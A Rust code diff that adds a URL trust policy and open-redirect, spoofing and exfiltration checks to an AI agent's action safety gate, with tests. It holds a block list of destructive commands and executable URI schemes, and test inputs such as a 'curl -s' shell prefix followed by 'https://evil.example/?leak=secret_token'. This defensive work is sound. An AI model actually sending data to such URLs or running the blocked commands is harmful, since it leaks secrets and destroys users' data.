@@ -59,6 +59,138 @@ impl TargetInfo {
     }
 }
 
+/// User-configurable safety preset for web URL trust decisions.
+#[derive(Debug, Clone, Copy, Default, PartialEq, Eq, Serialize, Deserialize)]
+#[serde(rename_all = "snake_case")]
+pub enum SafetyPreset {
+    Smooth,
+    #[default]
+    Balanced,
+    Strict,
+}
+
+/// Rust-owned trust policy persisted in `safety.toml`.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
+pub struct TrustPolicy {
+    #[serde(default)]
+    pub preset: SafetyPreset,
+    #[serde(default = "default_trusted_hosts")]
+    pub trusted_hosts: Vec<String>,
+}
+
+impl Default for TrustPolicy {
+    fn default() -> Self {
+        Self {
+            preset: SafetyPreset::Balanced,
+            trusted_hosts: default_trusted_hosts(),
+        }
+    }
+}
+
+/// Default trusted web hosts for `Smooth` and `Balanced` presets.
+#[must_use]
+pub fn default_trusted_hosts() -> Vec<String> {
+    [
+        "google.com",
+        "bing.com",
+        "duckduckgo.com",
+        "wikipedia.org",
+        "youtube.com",
+        "github.com",
+        "stackoverflow.com",
+        "docs.rs",
+    ]
+    .into_iter()
+    .map(str::to_string)
+    .collect()
+}
+
+/// Default path for `safety.toml` (`GLIDERUN_SAFETY_CONFIG` or `~/.config/gliderun/safety.toml`).
+#[must_use]
+pub fn default_safety_config_path() -> std::path::PathBuf {
+    if let Ok(override_path) = std::env::var("GLIDERUN_SAFETY_CONFIG")
+        && !override_path.trim().is_empty()
+    {
+        return std::path::PathBuf::from(override_path);
+    }
+    let home = std::env::var_os("HOME")
+        .or_else(|| std::env::var_os("USERPROFILE"))
+        .map(std::path::PathBuf::from)
+        .unwrap_or_else(|| std::path::PathBuf::from("."));
+    home.join(".config").join("gliderun").join("safety.toml")
+}
+
+/// Loads [`TrustPolicy`] from `path`, falling back to [`TrustPolicy::default`] if missing or invalid.
+#[must_use]
+pub fn load_trust_policy(path: &std::path::Path) -> TrustPolicy {
+    let Ok(raw) = std::fs::read_to_string(path) else {
+        return TrustPolicy::default();
+    };
+    let mut parsed: TrustPolicy = toml::from_str(&raw).unwrap_or_default();
+    parsed.trusted_hosts = parsed
+        .trusted_hosts
+        .iter()
+        .filter_map(|h| normalize_trusted_host(h))
+        .collect();
+    parsed
+}
+
+/// Atomically saves [`TrustPolicy`] to `path` with `0600` permissions on Unix.
+pub fn save_trust_policy(path: &std::path::Path, policy: &TrustPolicy) -> Result<(), String> {
+    let normalized = TrustPolicy {
+        preset: policy.preset,
+        trusted_hosts: policy
+            .trusted_hosts
+            .iter()
+            .filter_map(|h| normalize_trusted_host(h))
+            .collect(),
+    };
+    let serialized =
+        toml::to_string_pretty(&normalized).map_err(|e| format!("serialize safety.toml: {e}"))?;
+    if let Some(parent) = path.parent() {
+        std::fs::create_dir_all(parent).map_err(|e| format!("create safety config dir: {e}"))?;
+    }
+    let tmp_path = path.with_extension("toml.tmp");
+    #[cfg(unix)]
+    {
+        use std::io::Write;
+        use std::os::unix::fs::OpenOptionsExt;
+        let mut file = std::fs::OpenOptions::new()
+            .write(true)
+            .create(true)
+            .truncate(true)
+            .mode(0o600)
+            .open(&tmp_path)
+            .map_err(|e| format!("open safety.toml.tmp: {e}"))?;
+        file.write_all(serialized.as_bytes())
+            .map_err(|e| format!("write safety.toml.tmp: {e}"))?;
+    }
+    #[cfg(not(unix))]
+    {
+        std::fs::write(&tmp_path, serialized).map_err(|e| format!("write safety.toml.tmp: {e}"))?;
+    }
+    std::fs::rename(&tmp_path, path).map_err(|e| format!("rename safety.toml: {e}"))?;
+    Ok(())
+}
+
+impl TrustPolicy {
+    /// Loads the default `safety.toml`, falling back to [`TrustPolicy::default`].
+    #[must_use]
+    pub fn load_default() -> Self {
+        load_trust_policy(&default_safety_config_path())
+    }
+
+    /// Saves this policy to `path` atomically.
+    pub fn save_to_path(&self, path: &std::path::Path) -> Result<(), String> {
+        save_trust_policy(path, self)
+    }
+
+    /// Saves this policy to the default `safety.toml` path atomically.
+    pub fn save_default(&self) -> Result<(), String> {
+        save_trust_policy(&default_safety_config_path(), self)
+    }
+}
+
 /// Full context passed into [`evaluate_action_with_context`].
 #[derive(Debug, Clone, Default)]
 pub struct SafetyContext<'a> {
@@ -70,6 +202,7 @@ pub struct SafetyContext<'a> {
     pub recent_copy_window: Option<&'a str>,
     pub recent_typed_in_shell: Option<&'a str>,
     pub user_clarifications: &'a [(String, String)],
+    pub trust_policy: TrustPolicy,
 }
 
 /// Output of evaluating an [`Action`] against the safety gate.
@@ -229,7 +362,9 @@ pub fn evaluate_action_with_context(action: &Action, ctx: &SafetyContext<'_>) ->
             SafetyDecision::safe("read-only observation, callout, or task completion")
         }
         Action::Scroll { .. } => SafetyDecision::safe("non-destructive scroll"),
-        Action::OpenTarget { target } => evaluate_open_target(target, &context_lower),
+        Action::OpenTarget { target } => {
+            evaluate_open_target(target, &context_lower, &ctx.trust_policy)
+        }
         Action::Hotkey { keys } => evaluate_hotkey(keys, ctx),
         Action::TypeText { text, press_enter } => {
             evaluate_text_input(text, *press_enter, false, &context_lower, ctx)
@@ -243,7 +378,7 @@ pub fn evaluate_action_with_context(action: &Action, ctx: &SafetyContext<'_>) ->
     }
 }
 
-fn evaluate_open_target(target: &str, goal_lower: &str) -> SafetyDecision {
+fn evaluate_open_target(target: &str, goal_lower: &str, policy: &TrustPolicy) -> SafetyDecision {
     let trimmed = target.trim();
     let lower = trimmed.to_ascii_lowercase();
     if lower.contains("rm -rf")
@@ -262,33 +397,7 @@ fn evaluate_open_target(target: &str, goal_lower: &str) -> SafetyDecision {
     }
 
     if lower.starts_with("http://") || lower.starts_with("https://") {
-        if !goal_lower.contains(&lower) {
-            if trimmed.len() > 256 {
-                return SafetyDecision::confirm_strict(
-                    "opening unusually long URL (>256 chars, possible data exfiltration)",
-                );
-            }
-            if let Some(query_or_frag_len) = url_query_fragment_len(trimmed)
-                && query_or_frag_len > 120
-            {
-                return SafetyDecision::confirm_strict(
-                    "opening URL with unusually long query/fragment (possible data exfiltration)",
-                );
-            }
-            if has_high_entropy_url_token(trimmed, goal_lower) {
-                return SafetyDecision::confirm_strict(
-                    "opening URL with high-entropy path or query token (possible data exfiltration)",
-                );
-            }
-        }
-        if let Some(host) = extract_url_host(&lower)
-            && !host_mentioned_in_goal(&host, goal_lower)
-        {
-            return SafetyDecision::confirm_strict(format!(
-                "opening ungrounded web host '{host}' not mentioned in user goal"
-            ));
-        }
-        return SafetyDecision::safe("opening grounded web URL");
+        return evaluate_web_url(trimmed, goal_lower, policy);
     }
 
     if lower.starts_with("file://")
@@ -352,10 +461,12 @@ fn evaluate_text_input(
     ctx: &SafetyContext<'_>,
 ) -> SafetyDecision {
     let lower = text.to_ascii_lowercase();
-    let combined_lower = ctx
+    let combined_text = ctx
         .recent_typed_in_shell
         .filter(|s| !s.is_empty())
-        .map(|prev| format!("{}{lower}", prev.to_ascii_lowercase()));
+        .map(|prev| format!("{prev}{text}"));
+    let effective_text = combined_text.as_deref().unwrap_or(text);
+    let combined_lower = combined_text.as_ref().map(|s| s.to_ascii_lowercase());
     let effective_lower = combined_lower.as_deref().unwrap_or(&lower);
     let current_line_lower = effective_lower
         .rsplit('\n')
@@ -377,10 +488,13 @@ fn evaluate_text_input(
         );
     }
 
-    if let Some(host) = first_ungrounded_embedded_url_host(effective_lower, goal_lower) {
-        return SafetyDecision::confirm_strict(format!(
-            "typing ungrounded URL host '{host}' not mentioned in user goal"
-        ));
+    if let Some(worst_url_decision) = evaluate_embedded_urls(
+        effective_text,
+        effective_lower,
+        goal_lower,
+        &ctx.trust_policy,
+    ) {
+        return worst_url_decision;
     }
 
     if is_terminal_window(ctx) && !lower.trim().is_empty() && !goal_lower.contains(lower.trim()) {
@@ -749,36 +863,225 @@ fn is_file_manager_window(ctx: &SafetyContext<'_>) -> bool {
     lower == "files" || MANAGERS.iter().any(|m| lower.contains(m))
 }
 
-fn extract_url_host(url_lower: &str) -> Option<String> {
-    let rest = url_lower
-        .strip_prefix("https://")
-        .or_else(|| url_lower.strip_prefix("http://"))?;
-    let authority = rest.split(['/', '?', '#']).next()?;
-    let host_port = authority.rsplit('@').next().unwrap_or(authority);
-    let host = host_port.split(':').next()?.trim();
-    if host.is_empty() {
+/// Normalizes a host string: lowercases, handles `[ipv6]`, strips `:port`, and strips trailing `.`.
+#[must_use]
+pub fn normalize_host(raw: &str) -> Option<String> {
+    let trimmed = raw.trim().to_ascii_lowercase();
+    if trimmed.is_empty() {
+        return None;
+    }
+    let host_only = if trimmed.starts_with('[') {
+        let end = trimmed.find(']')?;
+        &trimmed[..=end]
+    } else {
+        trimmed.split(':').next()?
+    };
+    let clean = host_only.trim_end_matches('.');
+    if clean.is_empty() {
         None
     } else {
-        Some(host.to_string())
+        Some(clean.to_string())
     }
 }
 
-fn first_ungrounded_embedded_url_host(text_lower: &str, goal_lower: &str) -> Option<String> {
+/// Normalizes a trusted host entry, rejecting unsafe or ambiguous patterns.
+#[must_use]
+pub fn normalize_trusted_host(raw: &str) -> Option<String> {
+    let trimmed = raw.trim().to_ascii_lowercase();
+    let clean = trimmed.trim_end_matches('.');
+    if clean.is_empty()
+        || !clean.is_ascii()
+        || clean.contains(char::is_whitespace)
+        || clean.contains(['@', '\\', '/', ':', '[', ']'])
+        || !clean.contains('.')
+        || clean.contains("xn--")
+        || clean.split('.').any(|l| l.is_empty())
+        || clean.parse::<std::net::Ipv4Addr>().is_ok()
+        || clean.parse::<std::net::Ipv6Addr>().is_ok()
+        || clean
+            .split('.')
+            .all(|label| !label.is_empty() && label.bytes().all(|b| b.is_ascii_digit()))
+    {
+        return None;
+    }
+    Some(clean.to_string())
+}
+
+/// Returns `true` when `host` matches `trusted_hosts` exactly or via a `.` subdomain boundary.
+#[must_use]
+pub fn host_matches_trusted(host: &str, trusted_hosts: &[String]) -> bool {
+    let Some(norm_host) = normalize_host(host) else {
+        return false;
+    };
+    trusted_hosts.iter().any(|t| {
+        let t_norm = t.trim().to_ascii_lowercase();
+        let t_clean = t_norm.trim_end_matches('.');
+        !t_clean.is_empty() && (norm_host == t_clean || norm_host.ends_with(&format!(".{t_clean}")))
+    })
+}
+
+fn extract_url_authority(url_lower: &str) -> Option<&str> {
+    let rest = url_lower
+        .strip_prefix("https://")
+        .or_else(|| url_lower.strip_prefix("http://"))?;
+    rest.split(['/', '?', '#']).next()
+}
+
+fn extract_url_host(url_lower: &str) -> Option<String> {
+    let authority = extract_url_authority(url_lower)?;
+    let host_port = authority.rsplit('@').next().unwrap_or(authority);
+    normalize_host(host_port)
+}
+
+/// Returns `true` if `url_lower` looks like an open-redirect / bounce URL.
+#[must_use]
+pub fn is_open_redirect_url(url_lower: &str) -> bool {
+    let rest = url_lower
+        .strip_prefix("https://")
+        .or_else(|| url_lower.strip_prefix("http://"))
+        .unwrap_or(url_lower);
+    let path_and_query = match rest.find(['/', '?', '#']) {
+        Some(idx) => &rest[idx..],
+        None => return false,
+    };
+    const REDIRECT_MARKERS: [&str; 12] = [
+        "/url?",
+        "/l/?",
+        "/redirect",
+        "/ck/a",
+        "uddg=",
+        "btni=",
+        "=http:",
+        "=https:",
+        "=http%3a",
+        "=https%3a",
+        "=//",
+        "\\@",
+    ];
+    REDIRECT_MARKERS
+        .iter()
+        .any(|marker| path_and_query.contains(marker))
+}
+
+/// Unified web URL evaluator used by both `OpenTarget` and `TypeText`.
+#[must_use]
+pub fn evaluate_web_url(url: &str, goal_lower: &str, policy: &TrustPolicy) -> SafetyDecision {
+    let trimmed = url.trim();
+    let lower = trimmed.to_ascii_lowercase();
+
+    // Step 1: Hard floor across ALL presets (checked BEFORE grounded-host exemption).
+    if lower.contains("rm -rf")
+        || lower.contains("mkfs")
+        || lower.contains("shutdown")
+        || lower.contains("format ")
+    {
+        return SafetyDecision::blocked("target contains destructive system command");
+    }
+    if lower.starts_with("javascript:")
+        || lower.starts_with("vbscript:")
+        || lower.starts_with("ms-msdt:")
+        || lower.starts_with("data:text/html")
+    {
+        return SafetyDecision::blocked("target uses disallowed executable URI scheme");
+    }
+    if let Some(authority) = extract_url_authority(&lower)
+        && (authority.contains('@') || authority.contains('\\'))
+    {
+        return SafetyDecision::confirm_strict(
+            "URL authority contains '@' userinfo or '\\' (possible host spoofing)",
+        );
+    }
+    if !goal_lower.contains(&lower) {
+        if is_open_redirect_url(&lower) {
+            return SafetyDecision::confirm_strict(
+                "URL uses an open-redirect or bounce parameter not requested in user goal",
+            );
+        }
+        if trimmed.len() > 256 {
+            return SafetyDecision::confirm_strict(
+                "opening unusually long URL (>256 chars, possible data exfiltration)",
+            );
+        }
+        if let Some(query_or_frag_len) = url_query_fragment_len(trimmed)
+            && query_or_frag_len > 120
+        {
+            return SafetyDecision::confirm_strict(
+                "opening URL with unusually long query/fragment (possible data exfiltration)",
+            );
+        }
+        if has_high_entropy_url_token(trimmed, goal_lower) {
+            return SafetyDecision::confirm_strict(
+                "opening URL with high-entropy path or query token (possible data exfiltration)",
+            );
+        }
+    }
+
+    let Some(host) = extract_url_host(&lower) else {
+        return SafetyDecision::confirm_strict("URL has missing or invalid host");
+    };
+
+    // Step 2: Grounded host in user goal -> Safe.
+    if host_mentioned_in_goal(&host, goal_lower) {
+        return SafetyDecision::safe("opening grounded web URL");
+    }
+
+    // Step 3: Ungrounded plaintext http:// -> ConfirmStrict (even in Smooth).
+    if lower.starts_with("http://") {
+        return SafetyDecision::confirm_strict(format!(
+            "opening ungrounded plaintext http:// host '{host}' not mentioned in user goal"
+        ));
+    }
+
+    // Step 4: Ungrounded clean https://
+    if policy.preset != SafetyPreset::Strict && host_matches_trusted(&host, &policy.trusted_hosts) {
+        return SafetyDecision::safe(format!("opening trusted https:// host '{host}'"));
+    }
+
+    match policy.preset {
+        SafetyPreset::Smooth => SafetyDecision::confirm(format!(
+            "opening ungrounded https:// host '{host}' under Smooth preset"
+        )),
+        SafetyPreset::Balanced | SafetyPreset::Strict => SafetyDecision::confirm_strict(format!(
+            "opening ungrounded web host '{host}' not mentioned in user goal"
+        )),
+    }
+}
+
+fn risk_rank(risk: RiskLevel) -> u8 {
+    match risk {
+        RiskLevel::Safe => 0,
+        RiskLevel::Confirm => 1,
+        RiskLevel::ConfirmStrict => 2,
+        RiskLevel::Blocked => 3,
+    }
+}
+
+fn evaluate_embedded_urls(
+    text: &str,
+    text_lower: &str,
+    goal_lower: &str,
+    policy: &TrustPolicy,
+) -> Option<SafetyDecision> {
+    let mut worst: Option<SafetyDecision> = None;
     for prefix in ["https://", "http://"] {
         let mut search_from = 0;
         while let Some(rel_idx) = text_lower[search_from..].find(prefix) {
             let idx = search_from + rel_idx;
-            let slice = &text_lower[idx..];
+            let slice = &text[idx..];
             let token = slice.split_whitespace().next().unwrap_or(slice);
-            if let Some(host) = extract_url_host(token)
-                && !host_mentioned_in_goal(&host, goal_lower)
-            {
-                return Some(host);
+            let decision = evaluate_web_url(token, goal_lower, policy);
+            if decision.risk != RiskLevel::Safe {
+                let replace = worst
+                    .as_ref()
+                    .is_none_or(|prev| risk_rank(decision.risk) > risk_rank(prev.risk));
+                if replace {
+                    worst = Some(decision);
+                }
             }
             search_from = idx + prefix.len();
         }
     }
-    None
+    worst
 }
 
 fn url_query_fragment_len(url: &str) -> Option<usize> {
@@ -1332,5 +1635,125 @@ mod tests {
             "open github.com",
         );
         assert_eq!(spoof_decision.risk, RiskLevel::ConfirmStrict);
+    }
+
+    #[test]
+    fn trust_policy_web_url_presets_and_hard_floors() {
+        let balanced = TrustPolicy::default();
+        assert_eq!(balanced.preset, SafetyPreset::Balanced);
+        let strict = TrustPolicy {
+            preset: SafetyPreset::Strict,
+            ..TrustPolicy::default()
+        };
+        let smooth = TrustPolicy {
+            preset: SafetyPreset::Smooth,
+            ..TrustPolicy::default()
+        };
+
+        // 1. google.com/search?q=gliderun -> Safe in Balanced, ConfirmStrict in Strict
+        assert_eq!(
+            evaluate_web_url(
+                "https://www.google.com/search?q=gliderun",
+                "search gliderun",
+                &balanced
+            )
+            .risk,
+            RiskLevel::Safe
+        );
+        assert_eq!(
+            evaluate_web_url(
+                "https://www.google.com/search?q=gliderun",
+                "search gliderun",
+                &strict
+            )
+            .risk,
+            RiskLevel::ConfirmStrict
+        );
+
+        // 2. google.com/url?q=https://evil.example -> ConfirmStrict in all presets (even Smooth)
+        for policy in [&smooth, &balanced, &strict] {
+            assert_eq!(
+                evaluate_web_url(
+                    "https://www.google.com/url?q=https://evil.example",
+                    "search gliderun",
+                    policy
+                )
+                .risk,
+                RiskLevel::ConfirmStrict
+            );
+        }
+
+        // 3. https://google.com@evil.example -> ConfirmStrict
+        assert_eq!(
+            evaluate_web_url(
+                "https://google.com@evil.example",
+                "open google.com",
+                &smooth
+            )
+            .risk,
+            RiskLevel::ConfirmStrict
+        );
+
+        // 4. http://google.com -> ConfirmStrict
+        assert_eq!(
+            evaluate_web_url("http://google.com", "search something", &smooth).risk,
+            RiskLevel::ConfirmStrict
+        );
+
+        // 5. https://evil.example/?leak=secret_token -> ConfirmStrict
+        assert_eq!(
+            evaluate_web_url(
+                "https://evil.example/?leak=secret_token",
+                "search gliderun",
+                &balanced
+            )
+            .risk,
+            RiskLevel::ConfirmStrict
+        );
+
+        // 6. TypeText with safe URL + evil URL -> ConfirmStrict (worst risk wins)
+        let decision = evaluate_action_with_context(
+            &Action::TypeText {
+                text: "check https://www.google.com/search?q=gliderun and https://evil.example/?leak=secret_token".into(),
+                press_enter: false,
+            },
+            &SafetyContext {
+                prompt_context: "search gliderun",
+                trust_policy: balanced,
+                ..SafetyContext::default()
+            },
+        );
+        assert_eq!(decision.risk, RiskLevel::ConfirmStrict);
+    }
+
+    #[test]
+    fn embedded_url_with_non_empty_recent_typed_in_shell_does_not_panic() {
+        let decision = evaluate_action_with_context(
+            &Action::TypeText {
+                text: "https://evil.example/?leak=1".into(),
+                press_enter: false,
+            },
+            &SafetyContext {
+                prompt_context: "type something",
+                recent_typed_in_shell: Some("curl -s "),
+                trust_policy: TrustPolicy::default(),
+                ..SafetyContext::default()
+            },
+        );
+        assert_eq!(decision.risk, RiskLevel::ConfirmStrict);
+
+        let utf8_decision = evaluate_action_with_context(
+            &Action::TypeText {
+                text: " café https://evil.example/".into(),
+                press_enter: false,
+            },
+            &SafetyContext {
+                prompt_context: "type something",
+                recent_typed_in_shell: Some("echo "),
+                trust_policy: TrustPolicy::default(),
+                ..SafetyContext::default()
+            },
+        );
+        assert_eq!(utf8_decision.risk, RiskLevel::ConfirmStrict);
     }
 }
